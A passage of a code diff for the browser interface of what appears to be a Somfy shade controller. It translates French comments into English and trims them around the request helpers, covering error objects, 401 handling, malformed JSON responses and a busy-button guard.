     { bit: 2, key: 'SCHEDULE_MON' }, { bit: 4, key: 'SCHEDULE_TUE' }, { bit: 8, key: 'SCHEDULE_WED' },
     { bit: 16, key: 'SCHEDULE_THU' }, { bit: 32, key: 'SCHEDULE_FRI' }, { bit: 64, key: 'SCHEDULE_SAT' }, { bit: 1, key: 'SCHEDULE_SUN' }
@@ -849,30 +715,15 @@ function makeBool(val) {
     return false;
 }
 var httpStatusText = { '200': 'OK', '400': 'Bad Request', '401': 'Unauthorized', '403': 'Forbidden', '404': 'Not Found', '413': 'Payload Too Large', '500': 'Internal Server Error', '503': 'Service Unavailable' };
-// Équivalent fetch() des helpers XHR ci-dessous : il pose l'en-tête apikey, que fetch() n'ajoute pas
-// tout seul. Sans lui, dès que la sécurité est activée, tous les appels écrits en fetch() brut
-// (langues, onboarding...) recevaient le 401 en text/plain de Web::isAuthenticated() -- et r.json()
-// échouait dessus au lieu de remonter une erreur exploitable.
-// Renvoie le JSON de la réponse, ou rejette avec un objet {htmlError, service, desc} du même
-// format que celui produit par getJSON()/putJSONSync(), directement utilisable par ui.serviceError().
-// Un 401 sur n'importe quel appel signifie que la clé de session n'est plus acceptée : on le
-// signale une seule fois à la couche sécurité, qui se charge de redemander l'authentification.
 function noteAuthFailure(err) {
     if (!err || err.htmlError !== 401) return;
     if (typeof security !== 'undefined' && security.handleUnauthorized) security.handleUnauthorized();
 }
-// Construit l'objet d'erreur {htmlError, service, desc, data?} renvoyé par les callbacks de
-// getJSON/getJSONSync/putJSON/putJSONSync ci-dessous, et signale un 401 à la couche
-// sécurité -- centralisé après audit : ce bloc était dupliqué ~10 fois entre ces 5 fonctions et
-// avait divergé sans que ce soit voulu (noteAuthFailure() manquait dans le onerror de getJSON()
-// et putJSON(), un oubli de copier-coller que cette factorisation rend désormais impossible).
-// `data` : uniquement pour POST/PUT (les réponses en erreur y incluent le payload envoyé, absent
-// en GET puisqu'il n'y a rien à renvoyer).
 function _xhrError(xhr, method, url, data) {
     let err = xhr.response || {};
     if (typeof err !== 'object' || err === null) err = {};
     err.htmlError = xhr.status || 500;
-    // Statut 0 : aucune réponse (appareil injoignable), que le 500 ci-dessus ne dit pas.
+    // Status 0: no response at all (device unreachable), which the 500 above hides.
     if (!xhr.status) err.noResponse = true;
     err.service = `${method} ${url}`;
     if (typeof data !== 'undefined') err.data = data;
@@ -880,23 +731,13 @@ function _xhrError(xhr, method, url, data) {
     noteAuthFailure(err);
     return err;
 }
-// Un corps 200 que le navigateur n'arrive pas à analyser ne lève RIEN avec responseType='json' :
-// xhr.response vaut simplement null, et le callback part alors dans sa branche « succès » avec un
-// objet nul. C'est ainsi qu'une réponse /controller tronquée par le firmware se manifestait par un
-// « somfy is null » -- et, l'exception traversant xhr.onload, par un bandeau de chargement qui
-// tournait sans fin faute d'atteindre son overlay.remove().
-// Le contrôle ne porte QUE sur les réponses annoncées en JSON : une route qui répond 200 sans corps
-// donne aussi response === null, légitimement, et doit continuer de passer telle quelle.
+// With responseType='json' an unparsable 200 body throws nothing: xhr.response is just null and
+// would reach the success branch. Only JSON responses are checked: a 200 with no body is also null.
 function _jsonUnreadable(xhr) {
     return xhr.response === null && (xhr.getResponseHeader('content-type') || '').indexOf('json') >= 0;
 }
-// Erreur de la même forme que _xhrError(), donc directement consommable par ui.serviceError().
-// `code` est une CHAÎNE : serviceError() y cherche la clé ERR_RESP_MALFORMED et n'utilise le `desc`
-// ci-dessous qu'en repli, tant que la clé n'est pas au dictionnaire. Corollaire à ne pas oublier :
-// deux erreurs qui partagent un code deviennent indiscernables à l'écran une fois la clé posée --
-// le `truncated` du firmware porte donc son propre RESP_TRUNCATED (cf. Somfy.loadSomfy).
-// htmlError reste le statut réellement reçu (200) : c'est le corps qui est en cause, pas l'échange
-// HTTP, et inventer un 502 masquerait ce fait.
+// A string `code`: serviceError() shows ERR_<code> from the locales, `desc` until that key exists.
+// htmlError stays the status received (200): the body is at fault, not the HTTP exchange.
 function _malformedError(xhr, method, url, data) {
     let err = {
         htmlError: xhr.status || 200,
@@ -908,6 +749,8 @@ function _malformedError(xhr, method, url, data) {
     logger.error('Malformed response:', method, url);
     return err;
 }
+// fetch() counterpart of the XHR helpers: adds the apikey header and rejects with the same
+// error object, ready for ui.serviceError().
 function deviceFetch(url, opts) {
     const options = Object.assign({}, opts);
     options.headers = Object.assign({}, options.headers, { apikey: (typeof security !== 'undefined' ? security.apiKey : '') || '' });
@@ -916,8 +759,8 @@ function deviceFetch(url, opts) {
         return resp.text().then(txt => {
             if (!resp.ok) {
                 let err = {};
-                // Le corps peut être vide (401) ou non-JSON : on ne le parse qu'au mieux.
-                try { err = txt ? JSON.parse(txt) : {}; } catch (e) { /* corps non JSON */ }
+                // The body can be empty (401) or not JSON.
+                try { err = txt ? JSON.parse(txt) : {}; } catch (e) { /* not JSON */ }
                 err.htmlError = resp.status;
                 err.service = service;
                 if (typeof err.desc === 'undefined') err.desc = resp.statusText || httpStatusText[resp.status] || httpStatusText['500'];
@@ -944,17 +787,17 @@ function getJSON(url, cb) {
     xhr.onerror = () => cb(_xhrError(xhr, 'GET', url), null);
     xhr.send();
 }
-// Bouton pressé à l'instant : c'est lui qui porte l'attente d'une requête « Sync » qu'il lance.
-// Un clic ne donne pas le focus au bouton sous Safari, d'où l'écoute du clic plutôt que du focus.
+// The button just pressed shows the wait of the *Sync request it starts. Safari does not focus a
+// clicked button, hence the click listener.
 let _lastPress = null;
 document.addEventListener('click', (e) => {
     const b = e.target instanceof Element ? e.target.closest('button') : null;
-    // Bouton occupé (ui.busy) : aucun second envoi, ni à la souris ni par Entrée.
+    // Busy button (ui.busy): no second send, by mouse or Enter.
     if (b && b.classList.contains('is-busy')) { e.preventDefault(); e.stopImmediatePropagation(); return; }
     _lastPress = b ? { b, t: Date.now() } : null;
 }, true);
-// Dans le bouton s'il est encore à l'écran (pas celui d'une fenêtre qui se ferme), sinon l'écran
-// d'attente : tout de suite pour un enregistrement, après `delay` ms pour une lecture rapide.
+// In the button if it is still on screen (not in a closing window), else the wait overlay after
+// `delay` ms.
 function _syncWait(msgKey, delay) {
     const p = _lastPress;
     if (p && Date.now() - p.t < 1000 && p.b.isConnected && p.b.getClientRects().length && !p.b.closest('.overlay-exit'))
@@ -970,10 +813,8 @@ function getJSONSync(url, cb) {
         let xhr = new XMLHttpRequest();
         logger.debug('GET', url);
         xhr.responseType = 'json';
-        // finally : le callback s'exécute DANS ce gestionnaire, et toute exception qui en sort
-        // sautait le retrait du bandeau -- l'attente restait alors affichée pour de bon, sans que
-        // rien ne vienne jamais la relever.
-        // done() d'abord : le rappel peut lui-même désactiver le bouton qui portait l'attente.
+        // done() before the callback: an exception in it would leave the wait shown for good, and
+        // the callback may disable the button that carries the wait.
         xhr.onload = () => {
             done();
             if (xhr.status !== 200) cb(_xhrError(xhr, 'GET', url), null);
@@ -1018,7 +859,7 @@ function putJSONSync(url, data, cb) {
         xhr.setRequestHeader('Accept', 'application/json');
         xhr.setRequestHeader('apikey', security.apiKey);
         xhr.onload = () => {
-            done();   // cf. getJSONSync
+            done();   // see getJSONSync
             if (xhr.status !== 200) cb(_xhrError(xhr, 'PUT', url, data), null);
             else if (_jsonUnreadable(xhr)) cb(_malformedError(xhr, 'PUT', url, data), null);
             else cb(null, xhr.response);
